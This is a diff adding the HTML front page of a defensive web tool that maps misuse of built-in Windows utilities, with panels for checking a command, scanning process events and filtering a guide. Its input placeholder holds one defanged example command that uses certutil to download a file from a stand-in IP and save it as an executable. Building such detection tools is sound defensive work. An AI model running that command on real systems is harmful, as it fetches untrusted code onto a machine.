@@ -1,0 +1,45 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>LOLBIN mapper</title>
+  <script src="../../pyodide/pyodide.js"></script>
+  <script src="../../assets/pyshim.js" data-tool="lolbin-mapper-python" data-block=""></script>
+  <script src="theme.js"></script>
+  <link rel="stylesheet" href="../../fonts/fonts.css">
+  <link rel="stylesheet" href="base.css">
+  <link rel="stylesheet" href="style.css">
+  <script src="kit.js" defer></script>
+  <script src="app.js" defer></script>
+</head>
+<body>
+  <header class="top">
+    <a id="toolbox-link" class="toolbox-link" href="../../">Back to all 28 tools</a>
+    <h1>LOLBIN abuse mapper</h1>
+    <p class="lede">A field guide to everyday Windows tools that attackers borrow ("living off the land"), with how to spot each one being misused. Check a command, scan process events, or browse the guide.</p>
+  </header>
+  <main class="main">
+    <div class="two">
+      <section class="block">
+        <h2>Check a command</h2>
+        <textarea class="input" id="cmd" rows="3" placeholder="certutil -urlcache -split -f hxxp://203.0.113.5/a.txt a.exe"></textarea>
+        <div id="check" aria-live="polite"></div>
+      </section>
+      <section class="block">
+        <h2>Scan process events</h2>
+        <div class="load">
+          <button type="button" class="primary" id="sample">Scan the sample two weeks</button>
+          <label class="quiet file-btn">Open process events<input type="file" id="file" accept=".csv,.json,.txt"></label>
+          <span class="msg" id="msg" aria-live="polite"></span>
+        </div>
+        <div id="scan" aria-live="polite"></div>
+      </section>
+    </div>
+    <section class="block">
+      <div class="guide-head"><h2>The guide</h2><input class="input" id="filter" placeholder="Filter, e.g. download or T1218" aria-label="Filter the guide"></div>
+      <div class="cards" id="guide"></div>
+    </section>
+  </main>
+</body>
+</html>
